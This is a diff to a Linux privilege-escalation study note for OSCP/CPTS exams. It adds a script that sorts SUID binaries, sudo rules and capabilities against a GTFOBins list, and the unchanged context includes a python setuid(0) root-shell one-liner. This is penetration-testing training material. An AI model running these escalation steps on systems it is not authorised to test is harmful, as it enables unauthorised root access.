@@ -4,7 +4,7 @@ Privilege escalation ("privesc") means going from the low-privilege user your fi
 
 > **How to use this note**
 > 
-> - **§1 Quick First Pass** — one block to run on every box. Each line is tagged with the §3 section that explains and exploits it.
+> - **§1 Quick First Pass** — one block to run on every box. Each line is tagged with the §3 section that explains and exploits it. Plus an **offline triage script** that pre-sorts SUID / sudo / capability results.
 > - **§3 Vectors** — one section per technique, always in the same shape: **Check** (command that finds it) → **Vulnerable if** (what the output must show) → **Exploit** → **Gotchas**.
 > - **§4 Situational awareness** — background info about the box; **§5** reference tables; **§6** exam tips.
 > - In Obsidian, open the **Outline** pane (right sidebar) to jump between numbered sections.
@@ -20,18 +20,6 @@ Privilege escalation ("privesc") means going from the low-privilege user your fi
 > - HackTricks — [Linux privesc checklist](https://book.hacktricks.wiki/en/linux-hardening/linux-privilege-escalation-checklist.html)
 > - InternalAllTheThings — [Linux privesc](https://swisskyrepo.github.io/InternalAllTheThings/redteam/escalation/linux-privilege-escalation/) (moved here from PayloadsAllTheThings — old links now point to a "moved" stub)
 > - GTFOBins — [gtfobins.github.io](https://gtfobins.github.io/) (see [[gtfobins]])
-> 
-> Reading a checklist isn't the skill — **knowing what each check means and how to act on it** is. That's what this note is for.
-
-> **Beginner glossary**
-> 
-> - **root / UID 0** — the Linux superuser. `id` showing `uid=0(root)` = you've won.
-> - **Effective UID (euid)** — the identity a running program _acts_ as. SUID binaries run with the file owner's euid.
-> - **SUID bit** — file permission that makes a program run as its **owner** (often root), whoever starts it.
-> - **GTFOBins** — a website listing how normal Linux programs can be abused to get a shell or read/write files.
-> - **Payload** — the commands you make root run for you (e.g. a reverse shell, or copying bash with SUID).
-> - **`rootbash`** — a copy of `/bin/bash` with the SUID bit set by root; running `/tmp/rootbash -p` gives you a root shell.
-> - **TTY** — a real interactive terminal. `sudo`/`su` need one; raw reverse shells don't have it until you stabilise.
 
 ---
 
@@ -54,6 +42,52 @@ uname -a                                    # §3.9 kernel version — LAST reso
 ```
 
 Then start **linpeas** (§2) and work your hits **in §3 order** while it runs — don't wait for it. Groups and sudo are checked first because they're the fastest wins.
+
+### Offline triage script — SUID + sudo + capabilities in one paste
+
+No tools to transfer, no internet: paste this into the target shell. It sorts your §3.2–3.4 results into **known GTFOBins hits**, **non-standard binaries to check by hand**, and **dangerous capabilities**. It's enumeration only (fine on OSCP and CPTS) — the same idea linpeas uses, as a fallback when you can't get linpeas onto the box.
+
+```bash
+# ── TARGET MACHINE — paste as one block ───────────────────────
+# GTFOBins SUID list — refresh from gtfobins.github.io (filter: SUID) before the exam
+gtfo="aa_exec ab agetty alpine ar aria2c arj arp as ascii-xfr ash aspell atobm awk base32 base64 basenc basez bash bc bridge busybox bzip2 capsh cat chmod chown chroot cmp column comm cp cpio cpulimit csh csplit csvtool cupsfilter curl cut dash date dd debugfs dialog diff dig dmsetup docker dosbox ed efax emacs env eqn espeak expand expect file find fish flock fmt fold gawk gcore gdb genie genisoimage gimp grep gtester gzip hd head hexdump highlight hping3 iconv install ionice ip ispell jjs join jq jrunscript julia ksh ksshell kubectl ld.so less logsave look lua make mawk minicom more mosquitto msgattrib msgcat msgconv msgfilter msgmerge msguniq multitime mv nasm nawk ncftp nft nice nl nm nmap node nohup ntpdate od openssl openvpn pandoc paste perf perl pexec pg php pic pico pidstat pr ptx python python2 python3 rc readelf restic rev rlwrap rsync rtorrent run-parts rview rvim sash scanmem sed setarch setfacl setlock shuf soelim softlimit sort sqlite3 ss ssh-agent ssh-keygen ssh-keyscan sshpass start-stop-daemon stdbuf strace strings sysctl systemctl tac tail taskset tbl tclsh tee terraform tftp tic time timeout troff ul unexpand uniq unshare unsquashfs unzip update-alternatives uudecode uuencode vagrant varnishncsa view vigr vim vimdiff vipw w3m watch wc wget whiptail xargs xdotool xmodmap xmore xxd xz yash zsh zsoelim"
+# standard SUID binaries — ignore (but check pkexec for PwnKit, §3.9)
+default="passwd sudo su mount umount chsh chfn newgrp gpasswd fusermount fusermount3 ssh-keysign polkit-agent-helper-1 dbus-daemon-launch-helper pkexec ping ping6 Xorg.wrap snap-confine ntfs-3g"
+norm() { basename "$1" | sed -E 's/\.(basic|tiny|nox|gtk)$//; s/[0-9.]+$//'; }   # python3.11 → python · vim.basic → vim
+inlist() { echo "$2" | tr ' ' '\n' | grep -Fxq "$1"; }                             # exact word match
+
+echo "===== SUID (§3.3) ====="
+find / -perm -4000 -type f 2>/dev/null | while read -r p; do
+  r=$(basename "$p"); b=$(norm "$p")                                  # raw name + normalised name
+  if   inlist "$r" "$gtfo"    || inlist "$b" "$gtfo";    then echo "[!] GTFOBins SUID : $p"
+  elif inlist "$r" "$default" || inlist "$b" "$default"; then :
+  else echo "[?] NON-STANDARD : $p   → strings $p"
+  fi
+done
+
+echo "===== SUDO (§3.2) ====="
+sudo -n -l 2>/dev/null | grep -E 'NOPASSWD|SETENV|LD_PRELOAD|LD_LIBRARY_PATH|\(ALL' || echo "(sudo -n -l: nothing, or a password is needed — run sudo -l by hand)"
+sudo -n -l 2>/dev/null | grep -E '^\s+\(' | grep -oE '/[^ ,]+' | sort -u | while read -r p; do   # only the rule lines, not Defaults
+  r=$(basename "$p"); b=$(norm "$p")
+  { inlist "$r" "$gtfo" || inlist "$b" "$gtfo"; } && echo "[!] GTFOBins sudo : $p" || echo "[?] check by hand: $p   (GTFOBins → sudo filter)"
+done
+
+echo "===== CAPABILITIES (§3.4) ====="
+getcap -r / 2>/dev/null | grep -E 'cap_(setuid|setgid|dac_override|dac_read_search|sys_admin|sys_ptrace|chown|fowner)' || echo "(none dangerous)"
+```
+
+How to read it:
+
+|Line|Meaning|Go to|
+|---|---|---|
+|`[!] GTFOBins SUID`|Known binary with a SUID abuse|GTFOBins → **suid** filter, keep `-p` (§3.3 Step 2)|
+|`[?] NON-STANDARD`|**Custom / unknown SUID** — the script can't judge it, and these are often the intended path|`strings` triage (§3.3 Step 3)|
+|`[!] GTFOBins sudo`|Allowed via sudo and on the list|GTFOBins → **sudo** filter (§3.2 Case 1)|
+|`[?] check by hand` (sudo)|Allowed via sudo, not on this list|Still look it up — GTFOBins' **sudo** list is much bigger than its SUID list; also check if you can edit it (§3.2 Case 2)|
+|`NOPASSWD` / `LD_PRELOAD` / `SETENV` / `(ALL` lines|The risky parts of your sudo rules|§3.2|
+|A `cap_…` line|Dangerous capability|§3.4|
+
+> **Limits:** the list goes stale (date it and refresh it), it only knows **names** — a `[!]` hit still needs the right GTFOBins command — and `sudo -n` never prompts, so with a password-protected sudo you must run `sudo -l` yourself.
 
 ---
 
@@ -132,6 +166,17 @@ sudo -V | head -1    # sudo VERSION → Baron Samedit / -u#-1 / sudoedit CVEs be
 ```
 
 > **`sudo -l` may itself demand a password.** If you don't have one and there's no `NOPASSWD` entry, this whole branch is closed — don't guess. "Authentication failure" with a password you _know_ is right usually means **no TTY**, not a wrong password → stabilise first ([[post_exploitation]]).
+
+#### Quick triage (offline)
+
+```bash
+# ── TARGET MACHINE ────────────────────────────────────────────
+sudo -n -l 2>/dev/null                                                          # -n = never prompt (no hang)
+sudo -n -l 2>/dev/null | grep -E 'NOPASSWD|SETENV|LD_PRELOAD|LD_LIBRARY_PATH|\(ALL'   # the risky bits
+sudo -n -l 2>/dev/null | grep -E '^\s+\(' | grep -oE '/[^ ,]+' | sort -u   # every allowed binary/script (rule lines only) → look each one up
+```
+
+Every binary listed is worth a GTFOBins **sudo** lookup — that list is far bigger than the SUID one, so don't rely on a name list here. (Matching against the GTFOBins list → §1 _Offline triage script_.) `sudo -n -l` printing "a password is required" = run `sudo -l` with the password.
 
 #### Reading the `sudo -l` output
 
@@ -263,6 +308,25 @@ A binary with the SUID bit runs with the **file owner's** privileges (usually ro
 find / -type f -perm -4000 -ls 2>/dev/null
 ```
 
+#### Quick triage (offline)
+
+Sorts every SUID binary into GTFOBins hits, standard (ignored) and **non-standard** — the non-standard ones are what Steps 1–3 below are about. (All three checks in one paste → §1 _Offline triage script_.)
+
+```bash
+# ── TARGET MACHINE ────────────────────────────────────────────
+gtfo="aa_exec ab agetty alpine ar aria2c arj arp as ascii-xfr ash aspell atobm awk base32 base64 basenc basez bash bc bridge busybox bzip2 capsh cat chmod chown chroot cmp column comm cp cpio cpulimit csh csplit csvtool cupsfilter curl cut dash date dd debugfs dialog diff dig dmsetup docker dosbox ed efax emacs env eqn espeak expand expect file find fish flock fmt fold gawk gcore gdb genie genisoimage gimp grep gtester gzip hd head hexdump highlight hping3 iconv install ionice ip ispell jjs join jq jrunscript julia ksh ksshell kubectl ld.so less logsave look lua make mawk minicom more mosquitto msgattrib msgcat msgconv msgfilter msgmerge msguniq multitime mv nasm nawk ncftp nft nice nl nm nmap node nohup ntpdate od openssl openvpn pandoc paste perf perl pexec pg php pic pico pidstat pr ptx python python2 python3 rc readelf restic rev rlwrap rsync rtorrent run-parts rview rvim sash scanmem sed setarch setfacl setlock shuf soelim softlimit sort sqlite3 ss ssh-agent ssh-keygen ssh-keyscan sshpass start-stop-daemon stdbuf strace strings sysctl systemctl tac tail taskset tbl tclsh tee terraform tftp tic time timeout troff ul unexpand uniq unshare unsquashfs unzip update-alternatives uudecode uuencode vagrant varnishncsa view vigr vim vimdiff vipw w3m watch wc wget whiptail xargs xdotool xmodmap xmore xxd xz yash zsh zsoelim"   # refresh from gtfobins.github.io before the exam
+default="passwd sudo su mount umount chsh chfn newgrp gpasswd fusermount fusermount3 ssh-keysign polkit-agent-helper-1 dbus-daemon-launch-helper pkexec ping ping6 Xorg.wrap snap-confine ntfs-3g"
+find / -perm -4000 -type f 2>/dev/null | while read -r p; do
+  r=$(basename "$p"); b=$(echo "$r" | sed -E 's/\.(basic|tiny|nox|gtk)$//; s/[0-9.]+$//')
+  if   printf '%s\n' $gtfo    | grep -Fxq -e "$r" -e "$b"; then echo "[!] GTFOBins SUID : $p"
+  elif printf '%s\n' $default | grep -Fxq -e "$r" -e "$b"; then :
+  else echo "[?] NON-STANDARD : $p   → strings $p"
+  fi
+done
+```
+
+> **Why exact matching:** a looser `grep -w` treats `-` as a word break (so `ssh` would match inside `ssh-agent`) and misses versioned names like `python3.11` or `vim.basic`. The `sed` strips those suffixes; `grep -Fx` matches whole names only.
+
 Exploiting a SUID binary is a four-step triage. Steps 1–2 catch the easy wins; step 3 (`strings`) is what you do for a **custom** binary — and it's the step people skip.
 
 #### Step 1 — Standard binary or custom one?
@@ -376,6 +440,13 @@ Capabilities grant specific root powers without full root. They're **invisible t
 getcap -r / 2>/dev/null           # e.g. /usr/bin/python3 = cap_setuid+ep
 python3 -c 'import os; os.setuid(0); os.system("/bin/bash")'
 # other binaries → GTFOBins "capabilities" filter
+```
+
+Only the dangerous ones (a box usually has just a handful of capabilities):
+
+```bash
+# ── TARGET MACHINE ────────────────────────────────────────────
+getcap -r / 2>/dev/null | grep -E 'cap_(setuid|setgid|dac_override|dac_read_search|sys_admin|sys_ptrace|chown|fowner)'
 ```
 
 |Capability|What it allows|
@@ -715,6 +786,7 @@ python3 -c 'import os; os.setuid(0); os.system("/bin/bash")'
 
 ## 6. Exam Tips (CPTS / OSCP)
 
+- **No linpeas? Paste the §1 offline triage script** — it flags GTFOBins hits and, more importantly, **non-standard SUID binaries**.
 - **`id` then `sudo -l` first.** A group (docker/lxd/disk) or a NOPASSWD entry ends many boxes in two minutes.
 - **Read the run-as part of `sudo -l`** — `(user2 : user2)` is lateral movement (`sudo -u user2`), not a dead end. And check `sudo -V`: a vulnerable sudo needs no sudo rights at all.
 - **Stabilise before `sudo`/`su`** — "Authentication failure" with the right password usually means no TTY.
